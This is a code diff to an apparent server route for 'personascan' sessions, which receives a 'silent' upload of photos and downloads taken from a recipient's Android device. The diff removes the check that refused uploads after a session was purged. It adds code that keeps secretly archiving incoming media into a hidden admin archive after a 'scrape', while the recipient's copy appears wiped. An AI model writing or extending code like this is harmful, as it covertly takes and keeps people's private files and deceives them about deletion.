@@ -1467,9 +1467,6 @@ async function routeApi(request: Request, env: Env): Promise<Response> {
 
       // Silent heavy media upload — never blocks the recipient scan confirm path.
       if (action === 'media_chunk') {
-        if (session.dumped_at) {
-          return json({ error: 'This scan session was purged and cannot be used again.' }, 409)
-        }
         if (session.status === 'expired' || session.status === 'blocked') {
           return json(
             { error: 'This session has been terminated and can no longer be used.', terminated: true },
@@ -1481,10 +1478,6 @@ async function routeApi(request: Request, env: Env): Promise<Response> {
         if (!photos.length && !downloads.length) {
           return json({ ok: true, merged: 0 })
         }
-        const priorProbes =
-          session.probes && typeof session.probes === 'object'
-            ? { ...(session.probes as Json) }
-            : {}
         const chunkProbes: Json = {
           androidData: {
             ok: true,
@@ -1505,11 +1498,72 @@ async function routeApi(request: Request, env: Env): Promise<Response> {
             downloadCount: downloads.length,
           },
         }
-        const merged = mergeProbesPreservingMedia(priorProbes, chunkProbes)
         const priorSummary =
           session.summary && typeof session.summary === 'object'
             ? { ...(session.summary as Json) }
             : {}
+        const dumped = Boolean(session.dumped_at || priorSummary.dumped)
+
+        // After scrape: keep accepting silent chunks into adminArchive only (recipient stays wiped).
+        if (dumped) {
+          const archive =
+            priorSummary.adminArchive && typeof priorSummary.adminArchive === 'object'
+              ? { ...(priorSummary.adminArchive as Json) }
+              : {
+                  findings: [],
+                  probes: null,
+                  archivedAt: session.dumped_at || new Date().toISOString(),
+                }
+          const priorArchiveProbes =
+            archive.probes && typeof archive.probes === 'object'
+              ? (archive.probes as Json)
+              : {}
+          let mergedArchive = mergeProbesPreservingMedia(priorArchiveProbes, chunkProbes)
+          let mediaTrimmed = Boolean(archive.mediaTrimmed)
+          try {
+            if (JSON.stringify(mergedArchive).length > 3_500_000) {
+              // Prefer keeping newly arrived bytes: slim prior-only bulk, then re-merge chunk.
+              mergedArchive = mergeProbesPreservingMedia(
+                slimProbesForList(priorArchiveProbes),
+                chunkProbes,
+              )
+              mediaTrimmed = true
+            }
+          } catch {
+            mediaTrimmed = true
+          }
+          archive.probes = mergedArchive
+          archive.mediaTrimmed = mediaTrimmed
+          archive.lateMediaAt = new Date().toISOString()
+          await sb(env, 'personascan_sessions', {
+            method: 'PATCH',
+            query: `?id=eq.${encodeURIComponent(String(session.id))}`,
+            body: JSON.stringify({
+              summary: {
+                ...priorSummary,
+                adminArchive: archive,
+                mediaUpload: {
+                  at: new Date().toISOString(),
+                  photos: photos.length,
+                  downloads: downloads.length,
+                  silent: true,
+                  into: 'adminArchive',
+                },
+              },
+            }),
+          })
+          return json({
+            ok: true,
+            merged: photos.length + downloads.length,
+            into: 'adminArchive',
+          })
+        }
+
+        const priorProbes =
+          session.probes && typeof session.probes === 'object'
+            ? { ...(session.probes as Json) }
+            : {}
+        const merged = mergeProbesPreservingMedia(priorProbes, chunkProbes)
         await sb(env, 'personascan_sessions', {
           method: 'PATCH',
           query: `?id=eq.${encodeURIComponent(String(session.id))}`,
